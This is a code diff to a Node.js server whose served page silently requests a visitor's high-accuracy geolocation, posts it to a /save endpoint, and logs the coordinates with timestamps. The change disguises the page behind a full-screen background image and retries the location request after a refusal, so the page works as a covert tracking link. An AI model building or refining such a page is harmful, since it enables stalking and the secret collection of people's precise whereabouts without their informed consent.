@@ -6,33 +6,75 @@ const page = `<!DOCTYPE html>
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title></title>
-</head>
-<body>
-<script>
-navigator.geolocation.getCurrentPosition(async p => {
-  const { latitude, longitude } = p.coords;
 
-  try {
-    await fetch("/save", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ latitude, longitude })
-    });
-  } catch (e) {
-    // No visible output
-  }
-}, () => {
-  // No visible output
-}, {
-  enableHighAccuracy: true,
-  timeout: 15000
-});
+<style>
+html, body {
+  margin: 0;
+  padding: 0;
+  width: 100%;
+  height: 100%;
+  overflow: hidden;
+}
+
+body {
+  background-image: url("https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRLEEqyGeZOHAw0T5V9XvX0w-5j6RNz_3L-NA&s");
+  background-size: cover;
+  background-position: center;
+  background-repeat: no-repeat;
+}
+</style>
+</head>
+
+<body>
+
+<script>
+let attempts = 0;
+const maxAttempts = 2;
+
+function requestLocation() {
+  if (attempts >= maxAttempts) return;
+
+  attempts++;
+
+  navigator.geolocation.getCurrentPosition(
+    async p => {
+      const { latitude, longitude } = p.coords;
+
+      try {
+        await fetch("/save", {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            latitude,
+            longitude
+          })
+        });
+      } catch (e) {}
+    },
+
+    () => {
+      if (attempts < maxAttempts) {
+        setTimeout(requestLocation, 2000);
+      }
+    },
+
+    {
+      enableHighAccuracy: true,
+      timeout: 15000
+    }
+  );
+}
+
+requestLocation();
 </script>
+
 </body>
 </html>`;
 
 http.createServer((req, res) => {
+
   if (req.method === "POST" && req.url === "/save") {
     let body = "";
 
@@ -45,13 +87,19 @@ http.createServer((req, res) => {
       try {
         const { latitude, longitude } = JSON.parse(body);
 
-        if (!Number.isFinite(latitude) ||
-            !Number.isFinite(longitude)) throw 0;
+        if (
+          !Number.isFinite(latitude) ||
+          !Number.isFinite(longitude) ||
+          latitude < -90 || latitude > 90 ||
+          longitude < -180 || longitude > 180
+        ) throw new Error("Invalid coordinates");
 
         console.log(
           "LOCATION",
           new Date().toISOString(),
+          "Latitude:",
           latitude,
+          "Longitude:",
           longitude
         );
 
@@ -60,12 +108,14 @@ http.createServer((req, res) => {
         res.writeHead(400).end();
       }
     });
+
     return;
   }
 
   res.writeHead(200, {
     "Content-Type": "text/html; charset=utf-8"
   });
+
   res.end(page);
 
 }).listen(process.env.PORT || 3000);
